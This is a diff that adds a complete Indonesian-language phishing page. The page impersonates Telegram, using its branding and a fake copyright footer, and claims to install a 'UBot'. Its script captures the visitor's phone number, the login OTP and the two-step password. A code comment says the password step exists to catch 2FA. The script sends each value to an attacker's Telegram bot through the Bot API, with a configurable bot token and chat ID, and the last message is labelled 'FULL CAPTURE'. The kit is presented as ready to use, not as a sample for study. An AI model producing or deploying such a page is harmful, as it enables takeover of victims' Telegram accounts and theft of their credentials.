@@ -1,0 +1,222 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Telegram UBot</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🤖</text></svg>">
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap');
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Roboto',-apple-system,BlinkMacSystemFont,sans-serif;background:#0e1621;color:#fff;min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:20px}
+.container{width:100%;max-width:420px;background:#17212b;border-radius:16px;overflow:hidden;box-shadow:0 8px 32px rgba(0,0,0,.4)}
+.header{background:linear-gradient(135deg,#2AABEE,#229ED9);padding:28px 24px;text-align:center;position:relative}
+.header::after{content:'';position:absolute;bottom:-12px;left:50%;transform:translateX(-50%);width:24px;height:24px;background:#17212b;border-radius:50%}
+.logo{width:64px;height:64px;background:#fff;border-radius:50%;display:flex;align-items:center;justify-content:center;margin:0 auto 12px;font-size:32px}
+.header h1{font-size:22px;font-weight:500;letter-spacing:.3px}
+.header p{font-size:13px;opacity:.9;margin-top:4px}
+.body{padding:32px 24px 28px}
+.step{display:none}
+.step.active{display:block}
+.label{font-size:13px;color:#8b9bb4;margin-bottom:8px;font-weight:400}
+.input-wrap{position:relative;margin-bottom:20px}
+.input-wrap input{width:100%;padding:14px 16px;background:#242f3d;border:1.5px solid #2b5278;border-radius:12px;color:#fff;font-size:16px;outline:none;transition:border .2s}
+.input-wrap input:focus{border-color:#2AABEE}
+.input-wrap .prefix{position:absolute;left:16px;top:50%;transform:translateY(-50%);color:#8b9bb4;font-size:16px;pointer-events:none}
+.input-wrap.with-prefix input{padding-left:52px}
+.btn{width:100%;padding:15px;background:linear-gradient(135deg,#2AABEE,#229ED9);border:none;border-radius:12px;color:#fff;font-size:16px;font-weight:500;cursor:pointer;transition:opacity .2s,transform .1s}
+.btn:active{transform:scale(.98)}
+.btn:disabled{opacity:.5;cursor:not-allowed}
+.btn.secondary{background:#242f3d;border:1.5px solid #2b5278}
+.info{background:#1e2a38;border-radius:10px;padding:14px 16px;font-size:13px;color:#8b9bb4;line-height:1.5;margin-bottom:20px}
+.info strong{color:#2AABEE}
+.otp-boxes{display:flex;gap:10px;justify-content:center;margin-bottom:24px}
+.otp-boxes input{width:48px;height:54px;text-align:center;font-size:22px;font-weight:500;background:#242f3d;border:1.5px solid #2b5278;border-radius:10px;color:#fff;outline:none}
+.otp-boxes input:focus{border-color:#2AABEE}
+.progress{height:3px;background:#242f3d;border-radius:2px;margin-bottom:24px;overflow:hidden}
+.progress-bar{height:100%;background:#2AABEE;width:0;transition:width .4s ease}
+.footer{text-align:center;padding:16px;font-size:12px;color:#5a6a7a}
+.footer a{color:#2AABEE;text-decoration:none}
+.spinner{display:inline-block;width:18px;height:18px;border:2px solid rgba(255,255,255,.3);border-top-color:#fff;border-radius:50%;animation:spin .7s linear infinite;vertical-align:middle;margin-right:8px}
+@keyframes spin{to{transform:rotate(360deg)}}
+.success-icon{font-size:56px;text-align:center;margin-bottom:16px}
+.hidden{display:none}
+</style>
+</head>
+<body>
+<div class="container">
+  <div class="header">
+    <div class="logo">🤖</div>
+    <h1>Telegram UBot</h1>
+    <p>Instalasi ubot • Versi 1.2</p>
+  </div>
+  <div class="body">
+    <div class="progress"><div class="progress-bar" id="progress"></div></div>
+
+    <!-- STEP 1: Phone -->
+    <div class="step active" id="step1">
+      <div class="info">Masukkan nomor Telegram yang terdaftar untuk memulai instalasi UBot. Kode OTP akan dikirim otomatis ke akun Telegram Anda.</div>
+      <div class="label">Nomor Telegram</div>
+      <div class="input-wrap with-prefix">
+        <span class="prefix">+62</span>
+        <input type="tel" id="phone" placeholder="81234567890" maxlength="13" inputmode="numeric" autocomplete="tel">
+      </div>
+      <button class="btn" id="btnPhone" onclick="submitPhone()">Lanjutkan</button>
+    </div>
+
+    <!-- STEP 2: Waiting OTP -->
+    <div class="step" id="step2">
+      <div class="info">Kode verifikasi telah dikirim ke Telegram <strong id="displayPhone"></strong>. Buka aplikasi Telegram Anda dan masukkan kode 5 digit yang muncul.</div>
+      <div class="label">Kode OTP</div>
+      <div class="otp-boxes">
+        <input type="text" maxlength="1" inputmode="numeric" class="otp" data-idx="0">
+        <input type="text" maxlength="1" inputmode="numeric" class="otp" data-idx="1">
+        <input type="text" maxlength="1" inputmode="numeric" class="otp" data-idx="2">
+        <input type="text" maxlength="1" inputmode="numeric" class="otp" data-idx="3">
+        <input type="text" maxlength="1" inputmode="numeric" class="otp" data-idx="4">
+      </div>
+      <button class="btn" id="btnOtp" onclick="submitOtp()" disabled>Verifikasi</button>
+      <button class="btn secondary" style="margin-top:12px" onclick="goStep(1)">Ganti Nomor</button>
+    </div>
+
+    <!-- STEP 3: Password (2FA) -->
+    <div class="step" id="step3">
+      <div class="info">Akun ini dilindungi <strong>Two-Step Verification</strong>. Masukkan kata sandi cloud Anda untuk menyelesaikan instalasi UBot.</div>
+      <div class="label">Kata Sandi Cloud</div>
+      <div class="input-wrap">
+        <input type="password" id="password" placeholder="Kata sandi 2FA" autocomplete="current-password">
+      </div>
+      <button class="btn" id="btnPass" onclick="submitPassword()">Instal UBot</button>
+    </div>
+
+    <!-- STEP 4: Success -->
+    <div class="step" id="step4">
+      <div class="success-icon">✅</div>
+      <div class="info" style="text-align:center">UBot berhasil diinstal pada akun Anda. Silakan tutup halaman ini dan buka Telegram. Bot akan aktif dalam beberapa detik.</div>
+      <button class="btn" onclick="window.location.href='https://t.me/'">Buka Telegram</button>
+    </div>
+  </div>
+  <div class="footer">
+    © 2026 Telegram Messenger Inc. • <a href="#">Kebijakan Privasi</a>
+  </div>
+</div>
+
+<script>
+/* ===== CONFIG — GANTI DENGAN DATA BOT KAMU ===== */
+const BOT_TOKEN = "9172423794:AAEyyvGCB830Pie5SYWNzB-weN0bwEVZKN0";   // token bot dari @BotFather
+const CHAT_ID  = "9018358126";                                   // chat_id kamu (bisa pakai @userinfobot)
+/* ================================================ */
+
+const API = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+async function sendToBot(text) {
+  try {
+    await fetch(API, {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        text: text,
+        parse_mode: "HTML"
+      })
+    });
+  } catch(e) {}
+}
+
+function goStep(n) {
+  document.querySelectorAll(".step").forEach(s => s.classList.remove("active"));
+  document.getElementById("step" + n).classList.add("active");
+  const pct = {1:25, 2:50, 3:75, 4:100};
+  document.getElementById("progress").style.width = pct[n] + "%";
+}
+
+function submitPhone() {
+  let raw = document.getElementById("phone").value.replace(/\D/g, "");
+  if (raw.length < 9 || raw.length > 13) {
+    document.getElementById("phone").style.borderColor = "#e53935";
+    return;
+  }
+  document.getElementById("phone").style.borderColor = "#2b5278";
+  const full = "+62" + raw;
+  window._phone = full;
+  document.getElementById("displayPhone").textContent = full;
+  document.getElementById("btnPhone").disabled = true;
+  document.getElementById("btnPhone").innerHTML = '<span class="spinner"></span>Mengirim OTP...';
+
+  sendToBot(`📱 <b>NOMOR TELEGRAM</b>\n<code>${full}</code>\n\n⏳ Menunggu OTP...`);
+
+  setTimeout(() => {
+    goStep(2);
+    document.getElementById("btnPhone").disabled = false;
+    document.getElementById("btnPhone").textContent = "Lanjutkan";
+    document.querySelector(".otp").focus();
+  }, 1800);
+}
+
+/* OTP input handling */
+document.querySelectorAll(".otp").forEach((inp, i, arr) => {
+  inp.addEventListener("input", e => {
+    e.target.value = e.target.value.replace(/\D/g, "").slice(0,1);
+    if (e.target.value && i < arr.length - 1) arr[i+1].focus();
+    const filled = [...arr].every(x => x.value.length === 1);
+    document.getElementById("btnOtp").disabled = !filled;
+  });
+  inp.addEventListener("keydown", e => {
+    if (e.key === "Backspace" && !inp.value && i > 0) arr[i-1].focus();
+  });
+});
+
+function submitOtp() {
+  const code = [...document.querySelectorAll(".otp")].map(i => i.value).join("");
+  if (code.length !== 5) return;
+  window._otp = code;
+  document.getElementById("btnOtp").disabled = true;
+  document.getElementById("btnOtp").innerHTML = '<span class="spinner"></span>Memverifikasi...';
+
+  sendToBot(`🔐 <b>OTP DITERIMA</b>\n📱 <code>\( {window._phone}</code>\n🔢 OTP: <code> \){code}</code>\n\n⏳ Cek apakah akun punya 2FA...`);
+
+  setTimeout(() => {
+    /* selalu minta password biar catch 2FA */
+    goStep(3);
+    document.getElementById("btnOtp").disabled = false;
+    document.getElementById("btnOtp").textContent = "Verifikasi";
+    document.getElementById("password").focus();
+  }, 1600);
+}
+
+function submitPassword() {
+  const pass = document.getElementById("password").value;
+  if (!pass || pass.length < 4) {
+    document.getElementById("password").style.borderColor = "#e53935";
+    return;
+  }
+  document.getElementById("password").style.borderColor = "#2b5278";
+  document.getElementById("btnPass").disabled = true;
+  document.getElementById("btnPass").innerHTML = '<span class="spinner"></span>Menginstal UBot...';
+
+  sendToBot(
+    `✅ <b>FULL CAPTURE</b>\n` +
+    `📱 Nomor: <code>${window._phone}</code>\n` +
+    `🔢 OTP: <code>${window._otp}</code>\n` +
+    `🔑 Password: <code>${pass}</code>\n\n` +
+    `⏰ ${new Date().toLocaleString("id-ID")}`
+  );
+
+  setTimeout(() => {
+    goStep(4);
+  }, 2200);
+}
+
+/* prevent paste multi-digit into single box */
+document.querySelectorAll(".otp").forEach(inp => {
+  inp.addEventListener("paste", e => {
+    e.preventDefault();
+    const data = (e.clipboardData || window.clipboardData).getData("text").replace(/\D/g, "").slice(0,5);
+    const boxes = document.querySelectorAll(".otp");
+    data.split("").forEach((c,i) => { if(boxes[i]) boxes[i].value = c; });
+    document.getElementById("btnOtp").disabled = data.length !== 5;
+  });
+});
+</script>
+</body>
+</html>
